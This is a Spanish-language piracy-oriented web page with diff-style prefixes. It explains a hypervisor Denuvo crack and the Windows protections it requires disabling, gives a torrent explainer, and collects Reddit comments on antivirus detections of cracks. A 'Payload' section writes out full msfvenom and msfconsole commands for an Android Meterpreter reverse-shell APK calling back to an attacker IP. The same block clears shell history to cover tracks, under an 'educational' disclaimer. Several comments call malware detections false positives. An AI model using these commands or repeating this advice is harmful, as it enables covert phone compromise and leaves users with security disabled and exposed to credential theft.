+<p>Solo sabe esto, Denuvo es como un guardia de seguridad s&uacute;per s&uacute;per paranoico profundamente incrustado en el sistema, comprueba muchas cosas y muchas veces al ejecutar el juego, de ah&iacute; que haga que los m&eacute;todos de cracking tradicionales sean s&uacute;per dif&iacute;ciles, porque este guardia de seguridad es s&uacute;per diligente haciendo su trabajo, comprueba demasiadas cosas y demasiadas veces, y para evitarlo, necesitamos parchear estas comprobaciones manualmente una por una. (Hay algunas herramientas en manos privadas de los crackers para hacer las cosas m&aacute;s f&aacute;ciles pero lo fundamental no cambia)</p>
+<p>Pi&eacute;nsalo de esta manera, el juego, digamos Stellar Blade es un Club de Strip premium (que ya lo es en cierto modo lmao), y quieres entrar al club de strip, pero la tarifa de entrada es de 70 d&oacute;lares (bastante barato para un club pero ya entiendes la idea), no quieres pagar por eso, por supuesto, as&iacute; que te cuelas, lo cual ya es suficientemente dif&iacute;cil, ya que necesitas eludir las primeras comprobaciones especiales Pre OEP (esto es lo que se ejecuta justo antes de entregar el control al Punto de Entrada Original, tambi&eacute;n gestiona la validaci&oacute;n de tokens, caducidad, etc. para la gente que usa Activaciones Offline, asumamos que lo has eludido)</p>
+<p>Ahora est&aacute;s en el club, ves, pero inmediatamente ves a este guardia de seguridad Denuvo acerc&aacute;ndose a ti, y dice "Eh, &iquest;d&oacute;nde est&aacute; tu ticket?"</p>
+<p>Respondes con "Ah.... &iquest;ticket?"</p>
+<p>Y te echan (el juego se cierra)</p>
+<p>incluso si eludes eso, el guardia de seguridad volver&iacute;a inmediatamente y dir&iacute;a "&iquest;Por qu&eacute; vistes de azul? No permitimos ropa azul aqu&iacute;"</p>
+<p>Y t&uacute; dices "ahh visto azul..."</p>
+<p>Te echan</p>
+<p>y digamos que eludes todas esas, y te diviertes durante un par de minutos, yendo a otra sala ahora (pantalla de carga), entonces el guardia de seguridad viene otra vez, pregunt&aacute;ndote "&iexcl;Quiero ver tu firma, escr&iacute;bela en este papel, ahora mismo!"</p>
+<p>Intentas falsificar una firma de tu identidad fingida lo mejor que puedes, pero el guardia de seguridad de repente grita "&iexcl;Has tardado demasiado tiempo escribiendo esto! &iexcl;Eres un FALSO! &iexcl;FUERA AHORA!" y te echan otra vez (rip)</p>
+<p><span class="reddit-section-title">C&oacute;mo elude realmente Hypervisor esto</span></p>
+<p>Digamos, con Hypervisor, como eres un controlador mental, un maldito Lelouch o Jedi, entras al club, el guardia de seguridad te pregunta. "&iquest;D&oacute;nde est&aacute; tu ticket?"</p>
+<p>Levantas la mano, y dices "&iexcl;TENGO EL TICKET!" Controlas su mente, haci&eacute;ndole pensar que s&iacute; tienes el ticket.</p>
+<p>El guardia de seguridad dice inmediatamente "Oh disculpe, se&ntilde;or, culpa m&iacute;a, por favor disfrute"</p>
+<p>Pero luego vuelve, te mira y dice "Espera, &iquest;por qu&eacute; vistes de azul? No permitimos..."</p>
+<p>"&iexcl;NO VISTO DE AZUL!" Levantas la mano y le controlas la mente otra vez.</p>
+<p>Y te deja pasar porque tiene la mente controlada por ti.</p>
+<p>Lo mismo para la comprobaci&oacute;n de firma, "&iexcl;Escribe la firma ahora mismo!"</p>
+<p>"&iexcl;LA HE ESCRITO!"</p>
+<p>"Oh, por supuesto, disculpe la interrupci&oacute;n."</p>
+<p>As&iacute; que s&iacute;, as&iacute; es como funciona hypervisor, divagu&eacute; mucho aqu&iacute;, pero es algo necesario para que puedas entender c&oacute;mo se necesita realmente hypervisor y c&oacute;mo funciona.</p>
+<p>Ahora volvamos a lo que est&aacute;bamos diciendo.</p>
+<p><span class="reddit-section-title">&iquest;Qu&eacute; necesita realmente Hypervisor que desactives?</span></p>
+<p>Actualmente con el m&eacute;todo Kirigiri, estas son las cosas que necesitas desactivar antes de poder usar el crack Hypervisor.</p>
+<p>Integridad de Memoria (HVCI), Credential Guard, Windows Hello, Hyper-V, Driver Signature Enforcement (DSE).</p>
+<p>Sin embargo, lo que NO est&aacute; desactivado es:</p>
+<p>Secure Boot y EfiGuard</p>
+<p>D&eacute;jame explicar qu&eacute; son estas cosas que se desactivan una por una.</p>
+<p>Integridad de Memoria (HVCI), esta es una caracter&iacute;stica de seguridad introducida por Microsoft en 2016 como parte de Windows 10, (debut&oacute; en 2015 pero se lanz&oacute; oficialmente con Windows 10)</p>
+<p>esto es como una sala segura en tu Windows, as&iacute; que antes de que puedas instalar/usar un driver (cualquier cosa realmente, tu driver de GPU, tu impresora, etc.), Windows lo env&iacute;a a una sala segura, para examinarlo, comprueba su firma digital, si no es confiable, o est&aacute; manipulado, es enviado al reino de las sombras (o simplemente bloqueado lol)</p>
+<p>Tambi&eacute;n se asegura de que los drivers sean de Solo Lectura, para prevenir el Secuestro del Kernel.</p>
+<p>Entonces, la cuesti&oacute;n es que necesitamos cargar nuestros propios drivers y no podemos permitir que sea arrastrado a la sala segura, porque una vez all&iacute;, no podemos pasar y nuestro driver crack es golpeado y desechado, as&iacute; que, tiene que desaparecer.</p>
+<p>Credential Guard</p>
+<p>Esto es esencialmente un gran contenedor seguro para todas tus credenciales importantes, como tus tickets Kerberos, tus datos biom&eacute;tricos, y tus datos de autenticaci&oacute;n, no profundicemos en esto, d&eacute;jame resumir aqu&iacute;, todos tus secretos de red muy importantes se almacenan en esta gran caja segura, si la desactivas, un hacker, puede simplemente volcar tus credenciales o suplantarte a trav&eacute;s de la red.</p>
+<p>T&eacute;cnicamente hablando, esto es m&aacute;s un da&ntilde;o colateral, porque el crack Hypervisor no hace nada en este departamento pero tenerlo activado causa conflictos de virtualizaci&oacute;n con nuestro Hypervisor, as&iacute; que se desactiva.</p>
+<p>Windows Hello</p>
+<p>Esto almacena tus PINs, reconocimiento facial, y escaneos de huellas dactilares, etc., se desactiva porque depende de Credential Guard.</p>
+<p>Hyper-V</p>
+<p>El Hypervisor oficial de Windows, esto es lo principal para nosotros desactivar para poder cargar nuestro Hypervisor, pero no podemos desactivar esto y cargar nuestro Hypervisor, as&iacute; que todo lo anterior tiene que ser desactivado primero (que son las caracter&iacute;sticas VBS) y adicionalmente, debemos a&ntilde;adir opci&oacute;n de arranque para prevenir que Hyper-V se cargue.</p>
+<p>Driver Signature Enforcement (DSE)</p>
+<p>Esto es pr&aacute;cticamente lo m&aacute;s importante para nosotros desactivar. Porque con ello, Windows se asegura de que cada driver que carga tenga el certificado aprobado por Microsoft y nosotros no tenemos nada de eso. (Pero oye, si eres alg&uacute;n insider de Microsoft de alto nivel que quiera arriesgar su trabajo y potencialmente acabar en la c&aacute;rcel por esta comunidad y puntos de internet, si&eacute;ntete libre de contactar a Kirigiri, tambi&eacute;n esto es cuando cargas el script y reinicias el ordenador, ves una pantalla azul y tienes que presionar F7)</p>
+<p><span class="reddit-section-title">As&iacute; que, &iquest;cu&aacute;les son las consecuencias entonces?</span></p>
+<p>Primero de todo d&eacute;jame decir esto, con todas estas cosas desactivadas, tu Firewall de Windows, y Windows Defender seguir&aacute;n funcionando.</p>
+<p>Tu firewall continuar&aacute; funcionando perfectamente. Seguir&aacute; monitorizando tu tr&aacute;fico de internet, bloqueando conexiones entrantes no autorizadas, y deteniendo ataques b&aacute;sicos de red. No depende de Hyper-V o DSE para funcionar en absoluto.</p>
+<p>Y tu Windows Defender continuar&aacute; haciendo su trabajo tambi&eacute;n, escaneando activamente los archivos que descargas, monitorizando tu PC en busca de virus conocidos, y eliminando malware b&aacute;sico (por ejemplo, como un troyano est&aacute;ndar o un keylogger que descargaste accidentalmente de alg&uacute;n sitio sospechoso).</p>
+<p>Sin embargo, hay solo una pega, porque ahora has desactivado DSE y Hyper-V, Windows ahora est&aacute; dispuesto a aceptar cualquier archivo de driver subyacente sin firma. Esto abre la puerta a un tipo muy muy particular de Malware, Rootkits, o Driver Malware, y puede hacer grandes da&ntilde;os.</p>
+<p>Ya que, puede cargar su propio driver malicioso no firmado directamente en el Kernel de tu sistema, obtiene acceso a todo, puede apagar Windows Defender, a&ntilde;adir excepci&oacute;n al firewall, para que los hackers puedan acceder remotamente a tu PC, incrustarse por debajo del SO en (alias Rootkit)</p>
+<p><span class="reddit-section-title">&iquest;Ser&iacute;a hackeado si no revierto los ajustes simplemente visitando una p&aacute;gina web?</span></p>
+<p>No. Cuando visitas un sitio web, el navegador ejecuta los c&oacute;digos del sitio, como HTML, CSS y JS, etc., dentro de un entorno altamente restringido llamado sandbox. Para que un hacker comprometa tu PC solo por visitar una p&aacute;gina web, necesitan una cadena de exploits.</p>
+<p>Una vulnerabilidad de Ejecuci&oacute;n Remota de C&oacute;digo (RCE) para ejecutar c&oacute;digo malicioso dentro del navegador en primer lugar.</p>
+<p>Vulnerabilidad de Escape de Sandbox para salir del navegador e interactuar con el SO.</p>
+<p>Vulnerabilidad de Escalada de Privilegios para obtener control profundo a nivel administrativo o de kernel sobre tu PC.</p>
+<p>(As&iacute; es como algunas consolas son hackeadas realmente)</p>
+<p>Lo &uacute;nico que comprometemos con el crack Hypervisor es el tercer paso, pero el primero y el segundo permanecen fuertes disuadiendo este tipo de ataques.</p>
+<p>Asumiendo que actualizas tu navegador regularmente, un hacker necesitar&iacute;a lo que se llama un Exploit 0-Day para controlar tu PC, pero esta es la cuesti&oacute;n, un 0-day de navegador encadenado completamente funcional vale millones de d&oacute;lares, nadie va a desperdiciar sus 0-days de varios millones de d&oacute;lares en unos malditos jugadores aleatorios que quieren jugar a juegos Denuvo.</p>
+<p><span class="reddit-section-title">Pero c&oacute;mo ser&iacute;a hackeado realmente</span></p>
+<p>Simple, realmente descargas algo, que Windows Defender grita que es malicioso, y lo ejecutas. Como un virus tradicional.</p>
+<p>El ataque perfecto aqu&iacute; vendr&iacute;a realmente de, los propios crackers y repackers, como Kirigiri, Fitgal, y Dodi.</p>
+<p>Por ejemplo, Fit de repente pasa por una crisis de mediana edad o lo que sea y decide causar estragos absolutos en la comunidad pirata, ya que conf&iacute;as en ella, y ella te dice que no importa si Windows Defender piensa que mi repack HV es un virus porque es un falso positivo, lo instalas y eres hackeado.</p>
+<p>Sin embargo, eso no sucede realmente, tienen una reputaci&oacute;n que gestionar, y dudo mucho que alguien hiciera eso de repente.</p>
+<p>El otro vector de ataque es tambi&eacute;n ejecutar alg&uacute;n exe, podr&iacute;a ser algo de algunos sitios no confiables, etc., pero eso no es muy diferente de c&oacute;mo la gente suele ser hackeada, usando sitios no confiables.</p>
+<p><span class="reddit-section-title">&iquest;Deber&iacute;a revertir los ajustes despu&eacute;s de cada sesi&oacute;n de juego?</span></p>
+<p>t&eacute;cnicamente hablando, no, esto puede sorprender, pero si sabes lo que haces, mantienes tu navegador actualizado, y no descargas cosas de sitios no confiables, entonces est&aacute; bien (a menos que quieras jugar a juegos competitivos online de mierda, ya que el anti-cheat no funcionar&aacute; con estos ajustes desactivados, y esos juegos no se lanzar&aacute;n), no hay da&ntilde;o. Pero si descargas cosas aleatorias de internet, entonces seamos francos aqu&iacute;, no deber&iacute;as siquiera estar intentando hacer esto en primer lugar.</p>
+<p>Sobre Kirigiri y Voices38: Una publicaci&oacute;n con el t&iacute;tulo "Resident evil 9 has been cracked with hypervisor in less than an hour by Kirigiri" confirma el crackeo inicial por parte de Kirigiri. Posteriormente, Kirigiri comunic&oacute; en su Discord que "Voices est&aacute; crackeando RE9 ahora mismo, as&iacute; que no hay necesidad de actualizar el hypervisor", lo que indica su colaboraci&oacute;n en un nuevo m&eacute;todo para el mismo juego.</p>
+<p>Si necesitas conservar tu progreso del juego, ten en cuenta que los archivos de guardado del Hypervisor y los de Voices38 utilizan diferentes Steam IDs, lo que impide que el juego los reconozca directamente. Para solucionarlo, la comunidad recomienda usar la herramienta mhtame para extraer el Steam ID de ambas partidas y luego Mandarinjuice para firmar la partida antigua con el nuevo ID. Las rutas donde se almacenan estos archivos son: Ruta de las partidas de Hypervisor: C:\Users\Usuario\AppData\Roaming\GSE Saves\3764200\remote\win64_save</p>
+<p>Ruta de las partidas de Voices38: Program Files (x86)\steam\userdata\19627\3764200\remote\win64_save</p>
+</div>
+</article>
+<div class="card">
+<strong class="card-title">GitHub - Hypervisor Crack Audit</strong>
+<a href="https://github.com/RD945/hypervisor-crack-audit" rel="noopener" target="_self">
+                  https://github.com/RD945/hypervisor-crack-audit
+                </a>
+</div>
+<div class="card">
+<strong class="card-title">GitHub - HyperVision</strong>
+<a href="https://github.com/modgames44/HiperVisor-Denuvo" rel="noopener" target="_self">
+                  https://github.com/modgames44/HiperVisor-Denuvo
+                </a>
+</div>
+<button class="fxc-acc-collapse" type="button">[collapse]</button>
+</div></section><section class="fxc-acc-block fxc-pink" data-fxc-title="Payload"><button aria-controls="fxc-acc-payload" aria-expanded="false" class="fxc-acc-header" type="button"><span class="fxc-acc-title">Payload</span></button><div aria-hidden="true" class="fxc-acc-content" id="fxc-acc-payload">
+<article class="release-card command-card">
+<pre class="command-block">msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.236.135 LPORT=8443 -o
+/home/usuario/Escritorio/app.apk
+
+rm -rf /tmp/apk
+rm -rf /tmp/payload.apk
+rm ~/.zsh_history
+touch ~/.zsh_history
+exec zsh
+cd Escritorio
+keytool -genkeypair -v \
+    -alias metasploit \
+    -keystore "$HOME/android/metasploit.keystore" \
+    -storepass wrapper -keypass wrapper \
+    -keyalg RSA -validity 3650 \
+    -dname "CN=Usuario Kali, OU=Metasploit, O=Metasploit, L=Metasploit, ST=Metasploit,
+C=Unknown"
+
+msfconsole -q -x "use exploit/multi/handler;
+                    set PAYLOAD android/meterpreter/reverse_https;
+                    set LHOST 192.168.236.135;
+                    set LPORT 8443;
+                    exploit"  help</pre>
+<p>Este archivo contiene comandos de Metasploit para generar una aplicaci&oacute;n Android con una carga &uacute;til Meterpreter, es decir, una aplicaci&oacute;n que, si se instalara en un m&oacute;vil Android, intentar&iacute;a abrir una conexi&oacute;n remota hacia el ordenador del atacante.</p>
+<p>El primer comando usa msfvenom para crear una APK llamada app.apk. Esa aplicaci&oacute;n llevar&iacute;a dentro un payload android/meterpreter/reverse_tcp, configurado para conectarse a la IP 192.168.236.135 por el puerto 8443.</p>
+<p>Lo siguiente borra archivos temporales relacionados con APKs y tambi&eacute;n borra el historial de comandos. Luego entra en el escritorio con:</p>
+<pre>cd Escritorio</pre>
+<p>Despu&eacute;s usa keytool para crear una clave de firma Android llamada metasploit.keystore. Las APK de Android normalmente necesitan estar firmadas para poder instalarse, as&iacute; que este paso prepara una firma.</p>
+<p>Finalmente abre msfconsole y configura un handler, que es el receptor de Metasploit. Ese listener queda preparado para esperar una conexi&oacute;n entrante de un payload Android Meterpreter por HTTPS, usando la IP 192.168.236.135 y el puerto 8443.</p>
+<p>Hablando de los .apk generados por los comandos de msfvenom/Metasploit, depende sobre todo del targetSdkVersion declarado dentro del APK. Android 14 es el punto donde empiezan a no instalar muchos APKs as&iacute;.</p>
+<p>&ldquo;Este contenido es enteramente educativo; no busco promover la pirater&iacute;a.&rdquo;</p>
+</article>
+<div class="release-card media-card">
+<a href="IMG_Windows.jpg" rel="noopener">
+<img alt="IMG Windows" src="IMG_Windows.jpg"/>
+</a>
+</div>
+<button class="fxc-acc-collapse" type="button">[collapse]</button>
+</div></section><section class="fxc-acc-block fxc-green" data-fxc-title="Torrent"><button aria-controls="fxc-acc-torrent" aria-expanded="false" class="fxc-acc-header" type="button"><span class="fxc-acc-title">Torrent</span></button><div aria-hidden="true" class="fxc-acc-content" id="fxc-acc-torrent">
+<article class="release-card source-section">
+<p>Un archivo de extensi&oacute;n .torrent es un formato que ha convivido durante mucho tiempo en material de pirater&iacute;a, a&uacute;n as&iacute; conteniendo en ciertos casos material leg&iacute;timo. Este formato basa su funcionamiento en una red P2P que significa semilla a semilla, estos archivos suelen pesar unos pocos KB y con ellos se pueden obtener archivos de un tama&ntilde;o relevante. Esto es posible gracias al principio del servidor, es decir, un conjunto de ordenadores encendidos diariamente y conectados en todo momento a la red para compartir dichos archivos con otros usuarios a trav&eacute;s de programas que soportan este tipo de conexi&oacute;n llamada P2P.</p>
+<p>Pero &iquest;c&oacute;mo funciona realmente? Imaginemos un supuesto caso de que un usuario tiene una pel&iacute;cula en su port&aacute;til, tablet, pendrive o lo que sea, y resulta que la quiere compartir con alg&uacute;n amigo, familiar, vecino o quien sea, pero esa pel&iacute;cula est&aacute; en calidad 4K/UHD y pesa 80 GigaBytes (GB) y es mucho espacio respecto a los planes Gratuitos de los servicios en la nube como Mega (20-25 GB), o Google Drive (15 GB), etc. as&iacute; que decide descargarse un programa en su ordenador para crear un archivo de menos de 1 MB.</p>
+<p>Para ello navegar&aacute; y podr&aacute; instalar un programa llamado TransmissionBt (por ejemplo), y una vez en su interfaz crear&aacute; dicho archivo torrent a partir del v&iacute;deo pesado, dividi&eacute;ndolo en partes muy peque&ntilde;as.</p>
+<p>No es magia, no es malware, es algo que lleva existiendo desde antes de los a&ntilde;os 2000, cuando incluso artistas de aquella &eacute;poca distribu&iacute;an su propia m&uacute;sica similar a esta manera pero con el mismo funcionamiento interno.</p>
+<p>Pues resulta que este usuario se acaba de convertir en sembrador (seed) y par (peer). &iquest;Qu&eacute; significa eso? Significa que, mientras su port&aacute;til est&eacute; encendido, conectado a la red Wifi, y su archivo de video est&eacute; disponible con el mismo nombre y ruta de carpetas de Windows, Linux, macOS o el sistema operativo cual sea, las personas que dispongan de ese archivo torrent podr&aacute;n ir descargando dicha pel&iacute;cula UHD sin p&eacute;rdidas. Ahora bien, &iquest;cu&aacute;l es el riesgo real de esta tarea? Pues que se revela la direcci&oacute;n IP, que es un c&oacute;digo num&eacute;rico &uacute;nico de cada dispositivo electr&oacute;nico, mediante el cual en el peor de los casos puede servir de compuerta a terceros. Yo como usuario del torrenting puedo decir que nunca me ha ocurrido tal situaci&oacute;n extrema, ya que a pesar de que s&iacute; he obtenido malwares por esta v&iacute;a, no ha sido por la conexi&oacute;n sino por el tipo de archivo que, en ese caso, era un ejecutable. A&uacute;n as&iacute;, antes de que el usuario descargue los archivos, se puede ver el n&uacute;mero y nombre de los ficheros, lo cual no es un m&eacute;todo fiable 100%. En fin, esto lo digo con mis conocimientos actuales, experiencia, y con mis palabras. Y lo de seeds y peers que dec&iacute;amos antes, son lo siguiente: cantidad de usuarios compartiendo en este momento determinado y n&uacute;mero de usuarios, respectivamente.</p>
+</article>
+<button class="fxc-acc-collapse" type="button">[collapse]</button>
+</div></section><section class="fxc-acc-block fxc-pink" data-fxc-title="Cracks"><button aria-controls="fxc-acc-cracks" aria-expanded="false" class="fxc-acc-header" type="button"><span class="fxc-acc-title">Cracks</span></button><div aria-hidden="true" class="fxc-acc-content" id="fxc-acc-cracks">
+<article class="release-card media-card">
+<a href="150954529654763346.jpg" rel="noopener">
+<img alt="Cracks" loading="lazy" src="150954529654763346.jpg"/>
+</a>
+</article>
+<article class="release-card reddit-card enhanced-reddit-card">
+<h3 class="enhanced-reddit-title">REDDIT</h3>
+<div class="reddit-thread">
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Impossible_News4802</p>
+<p>&ldquo;Si lo sacaste de DODI y no de otro sitio ni de alg&uacute;n bot&oacute;n de descarga falso, entonces es seguro.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Impossible_News4802</p>
+<p>&ldquo;Los juegos piratas siempre dan falsos positivos; solo tienes que asegurarte de que lo que descargaste sea algo de DODI y no esos enlaces trampa de descarga. O simplemente espera y juega sobre seguro; es tu decisi&oacute;n, no la m&iacute;a.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: LeyaLove</p>
+<p>&ldquo;Probablemente sea un falso positivo. Me pasa todo el tiempo y nunca he tenido un problema. La mayor&iacute;a de las veces lo marca correctamente y lo muestra como una herramienta de crack, pero a veces lo muestra como otros tipos de malware. Esto es bastante normal porque los cracks y el malware comparten algunos comportamientos. Usan algunas de las mismas t&eacute;cnicas para funcionar, as&iacute; que los antivirus a veces los confunden.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: JamaicaCZ</p>
+<p>&ldquo;Falso positivo. Borra los enlaces a webs de pirater&iacute;a.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: JamaicaCZ</p>
+<p>&ldquo;Un mont&oacute;n de detecciones gen&eacute;ricas o de aprendizaje autom&aacute;tico / IA, mientras que el resto del an&aacute;lisis &mdash;la parte que realmente importa&mdash; no indica nada raro. Los detalles corresponden con lo que se supone que es el archivo y el an&aacute;lisis de comportamiento no muestra nada sospechoso. Todo eso, combinado con el hecho de que usaste fuentes de confianza, indica un falso positivo.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Just-ARA</p>
+<p>&ldquo;Comprueba qu&eacute; tipo de &ldquo;virus&rdquo; es. La mayor&iacute;a de los cracks se detectan como troyanos, pero tambi&eacute;n hay HackTools y otras cosas adicionales que hacen que el juego funcione crackeado. Lee.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: sirloindenial</p>
+<p>&ldquo;La raz&oacute;n es m&uacute;ltiple. Primero, crackear archivos de juegos literalmente es hackear los archivos para quitar el DRM. La t&eacute;cnica para manipular archivos y quitar o desactivar el DRM tambi&eacute;n es la misma t&eacute;cnica usada por malware. Segundo, los archivos crack se consideran aplicaciones potencialmente no deseadas, porque son archivos de pirater&iacute;a. Aseg&uacute;rate siempre de que la fuente sea segura. Comprueba tus enlaces, usa bloqueadores de anuncios y a veces revisa la comunidad por si hay avisos. A veces, aunque sea raro, un sitio leg&iacute;timo tambi&eacute;n puede verse comprometido. S&eacute; que eso exige mucha confianza, pero hoy en d&iacute;a es mucho mejor porque la comunidad est&aacute; m&aacute;s conectada y tiene m&aacute;s control, y ellos tambi&eacute;n quieren jugar. Ese resultado concreto para PlayGTAV.exe est&aacute; marcado como troyano VMProtect. VMProtect es un m&eacute;todo para encerrar ciertas partes del programa, en este caso el DRM. El malware tambi&eacute;n usa este m&eacute;todo. Puede que mi explicaci&oacute;n no sea perfecta, pero, resumido, es algo usado en archivos crackeados.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Cold-Lawfulness1128</p>
+<p>&ldquo;Lo siento, no s&eacute; c&oacute;mo diagnosticar este informe. Si descargas de una fuente de confianza, est&aacute; bien si lo marca como virus. Deber&iacute;a marcarlo como virus la mayor&iacute;a de las veces, porque as&iacute; es como funcionan los juegos crackeados.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: JiyuSuka</p>
+<p>&ldquo;Qu&iacute;talo. Me dio 44/71 en VirusTotal.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: T1AST</p>
+<p>&ldquo;Yo no me arriesgar&iacute;a; mejor prevenir que lamentar.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: mr_minecraft_glitch</p>
+<p>&ldquo;Elim&iacute;nalo inmediatamente.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: TAA4lyfboi</p>
+<p>&ldquo;Deber&iacute;as estar preocupado.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Makima--</p>
+<p>&ldquo;A m&iacute; me pas&oacute; que baj&eacute; un &aacute;lbum de m&uacute;sica de Arcane y dentro ven&iacute;a este mismo archivo. Windows Defender lo tom&oacute; como un troyano, as&iacute; que formate&eacute; la PC, pero realmente no tengo idea de qu&eacute; hace esta mierda.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Rockstar_Romeo69</p>
+<p>&ldquo;Soy nuevo en esto, as&iacute; que 40/72 detecciones me incomodan. El setup.exe estaba bien, pero el archivo PlayGTAV.exe que obtuve sali&oacute; con 40/72 en VirusTotal. Lo descargu&eacute; desde el sitio oficial de FitGirl Repacks. Ese archivo aparece como troyano. &iquest;Es seguro jugarlo? &iquest;Estar&iacute;an seguros mis datos importantes?&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Doom_Xlayer5555</p>
+<p>&ldquo;Tambi&eacute;n obtuve GTA V Enhanced por FitGirl. Me sale el mismo mensaje de Trojan Win32 Kepavll. Pero sigo us&aacute;ndolo. Tambi&eacute;n lo sub&iacute; a VirusTotal y veo que obtuve m&aacute;s de 45 advertencias despu&eacute;s de subir PlayGTAV.exe y runedll.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Doom_Xlayer5555</p>
+<p>&ldquo;Honestamente, no lo s&eacute;, t&iacute;o. Pero tener m&aacute;s de 45 advertencias en VirusTotal es una locura&hellip; aunque sigo jugando. El moderador de FitGirl dice que est&aacute; bien.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Doom_Xlayer5555</p>
+<p>&ldquo;Ahora tenemos que comprometernos un poco si queremos algo gratis; si hay algo importante en tu dispositivo, como datos bancarios o correo de trabajo, no corras el riesgo.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Doom_Xlayer5555</p>
+<p>&ldquo;S&iacute; tengo datos bancarios en el PC. Entonces lo quitar&eacute;. No puedo arriesgarme con datos bancarios.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: FuzzaBuzzMC_</p>
+<p>&ldquo;No uses DODI. Hay montones de botones de descarga falsos y enlaces; es muy dif&iacute;cil saber c&oacute;mo descargar algo leg&iacute;timamente. Lo hice hace unos d&iacute;as. El antivirus detect&oacute; un troyano importante. Y, curiosamente, hoy me hackearon la cuenta de Amazon.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Able-Temporary3664</p>
+<p>&ldquo;He descargado como 50 juegos y esta es la primera vez que me pasa algo as&iacute;. No estoy seguro de si fue ese archivo el que entreg&oacute; mi informaci&oacute;n, pero desde ese d&iacute;a me hackearon Instagram, Reddit y Discord, enviando c&oacute;digos de cupones aleatorios a mis mensajes privados y luego siguiendo subreddits raros. Vivo en India y no soy de Estados Unidos ni de Italia. He cambiado las contrase&ntilde;as, pero no tengo ni idea de qu&eacute; van a hacer ahora. Ejecut&eacute; netplwiz en mi PC y vi que yo era el &uacute;nico administrador. Ejecut&eacute; Windows Defender y nada.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Psycho1267</p>
+<p>&ldquo;Entonces parece que ya s&eacute; c&oacute;mo me hackearon hace dos semanas. Tambi&eacute;n descargu&eacute; algo de DODI &mdash;KCD2&mdash; y un d&iacute;a despu&eacute;s me hackearon Steam: vendieron todos los objetos y usaron el dinero de mi monedero. No era mucho y los objetos eran in&uacute;tiles, pero luego, unos d&iacute;as despu&eacute;s, me hackearon las cuentas de Meta y Discord, exactamente igual que a ti. Me quedar&eacute; con FitGirl a partir de ahora.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: oro1989</p>
+<p>&ldquo;En realidad a m&iacute; me hackearon por un juego descargado de FitGirl. El juego funcionaba y todo, pero Windows Defender lo marc&oacute; como troyano. Hice lo habitual: lo permit&iacute; y lo exclu&iacute;. Luego, dos d&iacute;as despu&eacute;s, me hackearon la cuenta de Microsoft y, de mis notas de OneNote, me robaron mi cartera de criptomonedas.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Antique-Specific-707</p>
+<p>&ldquo;Lo descargaste en el bot&oacute;n equivocado.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Recykill</p>
+<p>&ldquo;La gente no sabe navegar por muchos de los sitios de alojamiento. Esos sitios no pueden conseguir dinero de publicidad convencional porque alojan archivos il&iacute;citos, as&iacute; que acaban con anuncios sospechosos. Aunque los torrents en s&iacute; sean seguros, los sitios de alojamiento suelen lanzar ventanas emergentes sospechosas o enlaces falsos en la p&aacute;gina. Si haces clic en el equivocado, terminas descargando alguna basura. Eso, o la gente acaba en 1377x (fake) en vez de 1337x (real). O no se dan cuenta de que los keygens y otros archivos suelen ser marcados por antivirus por la naturaleza de lo que hacen, incluso si son seguros. B&aacute;sicamente, la gente necesita aprender a navegar estas cosas mejor con una combinaci&oacute;n de confianza comunitaria, sentido com&uacute;n de internet y diligencia con lo que clican.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Usuario de Reddit</p>
+<p>&ldquo;DODI es seguro, pero los sitios que usa para descargar son como agujeros llenos de virus. Si ves un torrent de DODI desde un buen sitio de torrents o desde cs.rin.ru, est&aacute; bien. Pero descargar desde los enlaces de su propio sitio es como un campo de minas.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Lord_Xarael</p>
+<p>&ldquo;F&iacute;jate en que incluso el autor original not&oacute; que esta tendencia empez&oacute; cuando los bloqueadores de anuncios dejaron de funcionar. Mucha gente no se da cuenta de cu&aacute;nta basura impiden ver y cu&aacute;ntas confusiones evitan. No fueron los repacks de DODI los que les dieron el susto, sino esos enlaces basura que ya no estaban bloqueados.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Usuario de Reddit</p>
